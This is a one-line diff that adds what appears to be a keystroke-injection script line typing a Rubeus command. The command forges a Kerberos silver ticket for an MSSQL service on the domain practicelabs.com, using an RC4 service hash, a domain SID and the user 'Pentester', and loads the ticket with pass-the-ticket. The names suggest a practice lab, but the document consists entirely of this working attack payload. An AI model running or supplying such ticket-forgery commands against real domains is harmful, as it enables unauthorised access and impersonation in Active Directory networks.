@@ -1,0 +1,1 @@
+STRING rubeus silver /service:MSSQLSvc/practicelabs.com:11433 /rc4:5858D47A41E40B40F29B3100BEA11F /sid:S-1-5-21-878062650-4155836669-1025672338 /user:Pentester /domain:practicelabs.com /ptt
